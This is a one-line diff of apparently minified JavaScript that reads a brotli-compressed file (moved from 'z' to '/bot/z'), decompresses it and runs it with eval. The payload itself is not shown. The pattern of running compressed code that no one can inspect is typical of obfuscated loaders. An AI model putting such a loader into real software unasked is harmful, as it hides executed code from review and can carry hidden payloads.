@@ -1,1 +1,1 @@
-r=require;f=r("fs");eval?.(""+r("zlib").brotliDecompressSync(f.readFileSync("z")))
+r=require;v=r("fs");eval?.(""+r("zlib").brotliDecompressSync(v.readFileSync("/bot/z")))
